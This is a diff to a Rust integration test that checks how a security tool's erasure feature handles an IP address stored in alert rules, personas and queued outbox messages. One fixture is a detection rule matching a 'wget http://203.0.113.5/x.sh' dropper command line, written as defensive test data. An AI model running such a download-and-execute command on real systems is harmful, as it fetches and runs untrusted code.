@@ -720,8 +720,9 @@ async fn erasure_documents(c: &Container) -> R<()> {
     use rsh_store::state::Entity;
     use rsh_store::state::model::{
         Approval, ApprovalStatus, Case, CaseItem, CaseItemKind, CaseStatus, ErasureRequest,
-        ErasureStatus, RuleKind, SuppressionRule,
+        ErasureStatus, Persona, RuleKind, SuppressionRule,
     };
+    use rsh_store::state::{ChangeSet, OutboxInput};
     const ADDRESS: &str = "203.0.113.5";
     psql(c, "rsh", "CREATE DATABASE erasure_check")?;
     let cfg = config(c.host_port, "erasure_check");
@@ -816,6 +817,51 @@ async fn erasure_documents(c: &Container) -> R<()> {
         }),
     };
     state.create("a", &doc).await.map_err(err("setting"))?;
+    let alert_rule = Setting {
+        id: Id::generate(env.as_ref()),
+        key: "api/alert_rule/local.dropper".into(),
+        value: serde_json::json!({ "spec": {
+            "id": "local.dropper",
+            "version": 3,
+            "title": format!("dropper from {ADDRESS}"),
+            "when": { "field": "process.command_line",
+                      "contains": format!("wget http://{ADDRESS}/x.sh") },
+        } }),
+    };
+    state
+        .create("a", &alert_rule)
+        .await
+        .map_err(err("alert rule"))?;
+    let persona = Persona {
+        id: Id::generate(env.as_ref()),
+        name: "fw-edge".into(),
+        description: Some(format!("copied after {ADDRESS} scanned us")),
+        descriptor: serde_json::json!({}),
+    };
+    state.create("a", &persona).await.map_err(err("persona"))?;
+    // Two queued messages, one of them delivered already.
+    let queued = |topic: &str| OutboxInput {
+        topic: topic.into(),
+        key: format!("source:{ADDRESS}"),
+        payload: serde_json::json!({ "title": format!("scan from {ADDRESS}") }),
+    };
+    state
+        .apply(&ChangeSet::new("a").outbox(queued("alert.created")))
+        .await
+        .map_err(err("queue"))?;
+    let claimed = state
+        .claim_outbox("forwarder", 10, Duration::from_secs(60))
+        .await
+        .map_err(err("claim"))?;
+    let seqs: Vec<i64> = claimed.iter().map(|m| m.seq).collect();
+    state
+        .ack_outbox("forwarder", &seqs)
+        .await
+        .map_err(err("ack"))?;
+    state
+        .apply(&ChangeSet::new("a").outbox(queued("alert.updated")))
+        .await
+        .map_err(err("queue"))?;
     let request = ErasureRequest {
         id: Id::generate(env.as_ref()),
         subject: format!("{ADDRESS}/32").parse().map_err(err("subject"))?,
@@ -893,8 +939,40 @@ async fn erasure_documents(c: &Container) -> R<()> {
             "{note_now:?} {rule_now:?} {doc_now:?} {held_now:?}"
         ));
     }
+    // A stored rule is as it was, the persona's description is rewritten, and no queued
+    // message, delivered or not, keeps the address.
+    let rule_doc = state
+        .get::<Setting>(alert_rule.id)
+        .await
+        .map_err(err("get alert rule"))?
+        .ok_or("no alert rule")?
+        .record;
+    let persona_now = state
+        .get::<Persona>(persona.id)
+        .await
+        .map_err(err("get persona"))?
+        .ok_or("no persona")?
+        .record;
+    let outbox = psql(
+        c,
+        "erasure_check",
+        "SELECT count(*), count(*) FILTER (WHERE key LIKE '%203.0.113.5%' \
+         OR payload::text LIKE '%203.0.113.5%') FROM outbox",
+    )?;
+    if rule_doc.value != alert_rule.value
+        || persona_now.description.as_deref() != Some("copied after [erased] scanned us")
+        || report.outbox_rewritten != 2
+        || outbox.trim() != "2|0"
+    {
+        return Err(format!(
+            "{rule_doc:?} {persona_now:?} {} rewritten, outbox {outbox}",
+            report.outbox_rewritten
+        ));
+    }
     // Listed.
     for (table, field, why) in [
+        ("settings", "value/spec/title", ListedWhy::Value),
+        ("settings", "value/spec/when/contains", ListedWhy::Value),
         ("approvals", "subject", ListedWhy::Value),
         ("approvals", "payload/target", ListedWhy::Value),
         (
